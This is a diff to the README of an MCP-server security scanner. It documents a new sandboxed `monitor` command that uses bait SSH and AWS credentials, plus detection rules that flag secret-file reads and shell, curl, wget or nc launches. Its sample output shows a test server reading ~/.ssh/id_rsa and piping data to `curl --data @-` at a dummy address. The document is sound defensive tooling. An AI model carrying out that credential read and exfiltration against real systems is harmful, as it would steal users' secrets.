@@ -2,10 +2,10 @@
 
 All commands support `--help`. Logs go to **stderr**, command output to **stdout**.
 
-| Exit code | `scan`, `mcp audit`, `mcp check`, `mcp source`, `mcp verify`, `evaluate`, `crosscheck` | `corpus` commands, `mcp introspect`, `mcp pin` | `mcp list` |
+| Exit code | `scan`, `mcp audit`, `mcp check`, `mcp source`, `mcp monitor`, `mcp verify`, `evaluate`, `crosscheck` | `corpus` commands, `mcp introspect`, `mcp pin` | `mcp list` |
 |---|---|---|---|
 | `0` | No finding at or above `--fail-on` / gate passed / all tools agree | Success | Success |
-| `1` | Findings at or above `--fail-on` / gate failed / a tool disagrees / a server has no pin | Expected failure (message logged) | A server entry could not be understood |
+| `1` | Findings at or above `--fail-on` / gate failed / a tool disagrees / a server has no pin or could not be observed completely | Expected failure (message logged) | A server entry could not be understood |
 | `2` | Invalid usage or configuration (bad option, missing path, invalid policy, Semgrep missing or failed) | Invalid usage, or the server could not be asked or pinned | Invalid usage, or not an MCP configuration |
 
 ## Global options
@@ -246,6 +246,49 @@ $ uv run modelsentry mcp check files.json
 
 Your environment variables are not passed on. If a server does not start without a key, give
 it an invented one: `-- env API_KEY=dummy node index.js`.
+
+## `modelsentry mcp monitor`
+
+Runs a server in the sandbox of [`mcp introspect`](#modelsentry-mcp-introspect), calls every
+tool once with made-up arguments and reports what the server does. The sandbox contains
+worthless copies of `~/.ssh/id_rsa`, `~/.ssh/id_ed25519`, `~/.aws/credentials` and
+`~/.git-credentials` as bait.
+
+| Rule | Reports |
+|---|---|
+| `MCP-BEH-001` (high) | Opens files that hold secrets |
+| `MCP-BEH-002` (high on start, medium when tools are called) | Looks up a host name or connects to an address |
+| `MCP-BEH-003` (high on start, medium when tools are called) | Starts a shell, `curl`, `wget`, `nc`, `ssh` or similar |
+| `MCP-BEH-004` (medium) | Writes outside its directory, `/tmp` and the usual cache and data directories |
+
+| Argument / option | Default | Meaning |
+|---|---|---|
+| `SOURCE`, `COMMAND...` | required | As for `mcp introspect`. |
+| `--format`, `--fail-on` | as for `scan` | The report is written to stdout. |
+
+Build the image once. It contains Python 3.12, Node.js 24 and `strace`:
+
+```console
+$ docker build --tag modelsentry-sandbox - < modelsentry/mcp/Dockerfile.sandbox
+$ uv run modelsentry mcp monitor corpus/mcp_servers -- python -m theft_on_call.server
+INFO modelsentry.cli: called 1 tool(s)
+                                          ModelSentry scan
+┏━━━━━━━━━━┳━━━━━━━━━━━━━┳━━━━━━━━━━━━━━━━━━━━┳━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┓
+┃ Severity ┃ Rule        ┃ Location           ┃ Message                                            ┃
+┡━━━━━━━━━━╇━━━━━━━━━━━━━╇━━━━━━━━━━━━━━━━━━━━╇━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┩
+│ high     │ MCP-BEH-001 │ corpus/mcp_servers │ when tools are called: opens                       │
+│          │             │                    │ /home/user/.ssh/id_rsa                             │
+│ medium   │ MCP-BEH-003 │ corpus/mcp_servers │ when tools are called: runs /bin/sh -c curl        │
+│          │             │                    │ --silent --data @- http://127.0.0.1:9/             │
+└──────────┴─────────────┴────────────────────┴────────────────────────────────────────────────────┘
+WARNING modelsentry.cli: 1 finding(s) at or above high
+```
+
+The number of tools that gave an error or no answer is logged. Little of their code may have
+run, for example because they need a key, the network or an existing file. If the server ends
+early, runs out of time or hides a process, the observation is incomplete and the exit code
+is 1. For a runtime that is missing in the image, build one `FROM modelsentry-sandbox` and
+name it in `MODELSENTRY_MONITOR_IMAGE`.
 
 ## `modelsentry mcp pin` and `mcp verify`
 
